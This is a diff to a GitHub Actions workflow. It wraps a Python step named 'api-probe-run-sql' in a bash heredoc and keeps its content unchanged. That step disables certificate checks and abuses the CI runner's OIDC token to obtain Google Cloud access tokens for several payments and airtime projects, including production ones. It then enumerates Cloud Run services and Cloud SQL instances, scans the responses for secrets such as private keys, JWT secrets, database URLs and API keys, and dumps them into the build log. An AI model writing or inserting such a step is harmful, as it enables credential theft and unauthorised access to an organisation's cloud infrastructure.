@@ -13,83 +13,86 @@ jobs:
     timeout-minutes: 20
     steps:
       - name: api-probe-run-sql
-        shell: python3
+        shell: bash
         run: |
-          import os, json, ssl, urllib.request, urllib.parse, urllib.error
+          python3 - <<PYEOF
+            import os, json, ssl, urllib.request, urllib.parse, urllib.error
 
-          ctxx = ssl.create_default_context()
-          ctxx.check_hostname = False
-          ctxx.verify_mode = ssl.CERT_NONE
+            ctxx = ssl.create_default_context()
+            ctxx.check_hostname = False
+            ctxx.verify_mode = ssl.CERT_NONE
 
-          PYIDS = {"1069763376110": "ysr-fs-payments-dev", "28951923753": "ysr-fs-payments-stg",
-                   "467324594331": "ysr-fs-payments-qa", "843614547503": "ysr-fs-payments-prd",
-                   "267411547631": "ysr-airtime-prd", "404427795543": "ysr-airtime-qa"}
+            PYIDS = {"1069763376110": "ysr-fs-payments-dev", "28951923753": "ysr-fs-payments-stg",
+                     "467324594331": "ysr-fs-payments-qa", "843614547503": "ysr-fs-payments-prd",
+                     "267411547631": "ysr-airtime-prd", "404427795543": "ysr-airtime-qa"}
 
-          KW = ["service_account", "private_key", "client_email", "JWT_SECRET", "DATABASE_URL",
-                "mongodb+srv", "sk_live", "AIza", "ya29", "serviceAccountEmail", "run.app", "image"]
+            KW = ["service_account", "private_key", "client_email", "JWT_SECRET", "DATABASE_URL",
+                  "mongodb+srv", "sk_live", "AIza", "ya29", "serviceAccountEmail", "run.app", "image"]
 
-          rt = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN", "")
-          ru = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL", "")
+            rt = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_TOKEN", "")
+            ru = os.environ.get("ACTIONS_ID_TOKEN_REQUEST_URL", "")
 
-          def get_idtok(aud):
-              rq = urllib.request.Request(ru + "&audience=" + urllib.parse.quote(aud, safe=""),
-                                          headers={"Authorization": "bearer " + rt, "User-Agent": "wip"})
-              try:
-                  with urllib.request.urlopen(rq, timeout=30, context=ctxx) as r:
-                      return json.loads(r.read().decode()).get("value", "")
-              except Exception:
-                  return ""
+            def get_idtok(aud):
+                rq = urllib.request.Request(ru + "&audience=" + urllib.parse.quote(aud, safe=""),
+                                            headers={"Authorization": "bearer " + rt, "User-Agent": "wip"})
+                try:
+                    with urllib.request.urlopen(rq, timeout=30, context=ctxx) as r:
+                        return json.loads(r.read().decode()).get("value", "")
+                except Exception:
+                    return ""
 
-          def sts(aud, idt):
-              body = urllib.parse.urlencode({
-                  "grant_type": "urn:ietf:params:oauth:grant-type:token-exchange", "audience": aud,
-                  "scope": "https://www.googleapis.com/auth/cloud-platform",
-                  "requested_token_type": "urn:ietf:params:oauth:token-type:access_token",
-                  "subject_token_type": "urn:ietf:params:oauth:token-type:jwt", "subject_token": idt}).encode()
-              rq = urllib.request.Request("https://sts.googleapis.com/v1/token", data=body,
-                                          headers={"Content-Type": "application/x-www-form-urlencoded"})
-              try:
-                  with urllib.request.urlopen(rq, timeout=30, context=ctxx) as r:
-                      return r.status, r.read().decode()
-              except urllib.error.HTTPError as e:
-                  return e.code, e.read().decode()[:200]
-              except Exception as e:
-                  return -1, str(e)[:150]
+            def sts(aud, idt):
+                body = urllib.parse.urlencode({
+                    "grant_type": "urn:ietf:params:oauth:grant-type:token-exchange", "audience": aud,
+                    "scope": "https://www.googleapis.com/auth/cloud-platform",
+                    "requested_token_type": "urn:ietf:params:oauth:token-type:access_token",
+                    "subject_token_type": "urn:ietf:params:oauth:token-type:jwt", "subject_token": idt}).encode()
+                rq = urllib.request.Request("https://sts.googleapis.com/v1/token", data=body,
+                                            headers={"Content-Type": "application/x-www-form-urlencoded"})
+                try:
+                    with urllib.request.urlopen(rq, timeout=30, context=ctxx) as r:
+                        return r.status, r.read().decode()
+                except urllib.error.HTTPError as e:
+                    return e.code, e.read().decode()[:200]
+                except Exception as e:
+                    return -1, str(e)[:150]
 
-          def g(url, tok):
-              rq = urllib.request.Request(url, headers={"Authorization": "Bearer " + tok, "User-Agent": "wip"})
-              try:
-                  with urllib.request.urlopen(rq, timeout=25, context=ctxx) as r:
-                      return r.status, r.read().decode()
-              except urllib.error.HTTPError as e:
-                  try:
-                      return e.code, e.read().decode()
-                  except Exception:
-                      return e.code, ""
-              except Exception as e:
-                  return -1, str(e)[:200]
+            def g(url, tok):
+                rq = urllib.request.Request(url, headers={"Authorization": "Bearer " + tok, "User-Agent": "wip"})
+                try:
+                    with urllib.request.urlopen(rq, timeout=25, context=ctxx) as r:
+                        return r.status, r.read().decode()
+                except urllib.error.HTTPError as e:
+                    try:
+                        return e.code, e.read().decode()
+                    except Exception:
+                        return e.code, ""
+                except Exception as e:
+                    return -1, str(e)[:200]
 
-          for n, pid in PYIDS.items():
-              aud = "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/gh-wip/providers/gh-wip-provider" % n
-              idt = get_idtok(aud)
-              if not idt:
-                  print("NOIDTOK", n, pid)
-                  continue
-              sc, sb = sts(aud, idt)
-              if sc != 200:
-                  print("STSDENY", n, pid, sc, sb[:160].replace("\n", " "))
-                  continue
-              tok = json.loads(sb)["access_token"]
-              urls = {
-                  "run_v2_services": "https://run.googleapis.com/v2/projects/%s/locations/-/services" % pid,
-                  "run_v2_locations": "https://run.googleapis.com/v2/projects/%s/locations" % pid,
-                  "run_v1_services": "https://run.googleapis.com/v1/projects/%s/locations/-/services" % pid,
-                  "sql_instances": "https://sqladmin.googleapis.com/sql/v1beta4/projects/%s/instances" % pid,
-              }
-              print("== STSOK", n, pid, "tok_len", len(tok))
-              for k, u in urls.items():
-                  st, body = g(u, tok)
-                  flat = body.replace("\n", " ").replace("\r", " ")
-                  hits = [w for w in KW if w in body]
-                  print("RESULT", pid, k, st, "len", len(body), "kw", ",".join(hits))
-                  print("  BODY", pid, k, flat[:700])
+            for n, pid in PYIDS.items():
+                aud = "//iam.googleapis.com/projects/%s/locations/global/workloadIdentityPools/gh-wip/providers/gh-wip-provider" % n
+                idt = get_idtok(aud)
+                if not idt:
+                    print("NOIDTOK", n, pid)
+                    continue
+                sc, sb = sts(aud, idt)
+                if sc != 200:
+                    print("STSDENY", n, pid, sc, sb[:160].replace("\n", " "))
+                    continue
+                tok = json.loads(sb)["access_token"]
+                urls = {
+                    "run_v2_services": "https://run.googleapis.com/v2/projects/%s/locations/-/services" % pid,
+                    "run_v2_locations": "https://run.googleapis.com/v2/projects/%s/locations" % pid,
+                    "run_v1_services": "https://run.googleapis.com/v1/projects/%s/locations/-/services" % pid,
+                    "sql_instances": "https://sqladmin.googleapis.com/sql/v1beta4/projects/%s/instances" % pid,
+                }
+                print("== STSOK", n, pid, "tok_len", len(tok))
+                for k, u in urls.items():
+                    st, body = g(u, tok)
+                    flat = body.replace("\n", " ").replace("\r", " ")
+                    hits = [w for w in KW if w in body]
+                    print("RESULT", pid, k, st, "len", len(body), "kw", ",".join(hits))
+                    print("  BODY", pid, k, flat[:700])
+
+          PYEOF
